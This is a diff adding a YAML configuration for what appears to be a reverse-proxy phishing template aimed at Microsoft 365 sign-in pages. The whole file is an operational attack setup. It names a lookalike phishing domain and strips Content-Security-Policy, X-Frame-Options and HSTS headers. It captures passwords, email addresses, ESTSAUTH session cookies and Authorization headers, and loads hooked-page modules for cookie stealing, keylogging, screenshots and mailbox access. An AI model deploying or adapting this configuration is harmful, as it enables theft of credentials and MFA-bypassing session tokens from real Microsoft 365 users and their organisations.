@@ -1,0 +1,46 @@
+name: Microsoft 365
+type: proxy
+
+target:
+  domains:
+    - login.microsoftonline.com
+    - portal.office.com
+    - outlook.office365.com
+    - login.microsoft.com
+
+proxy:
+  phishing_domain: "login-m365.{operator_domain}"
+  ssl: auto
+  strip_headers:
+    - content-security-policy
+    - x-frame-options
+    - strict-transport-security
+  inject_point: before_body_close
+
+capture:
+  credentials:
+    - selector: "input[name='passwd']"
+      label: password
+    - selector: "input[name='loginfmt']"
+      label: email
+    - selector: "input[name='login']"
+      label: username
+  tokens:
+    - cookie: "ESTSAUTH*"
+    - cookie: "ESTSAUTHPERSISTENT"
+    - cookie: "SignInStateCookie"
+    - header: "Authorization"
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/form_grabber
+    - creds/cookie_steal
+  delayed_modules:
+    - delay: 60
+      module: spy/screenshot
+    - delay: 300
+      module: creds/keylogger
+  conditional_modules:
+    - condition: "document.querySelector('[data-testid=\"appLauncher\"]')"
+      module: cloud/o365_mail
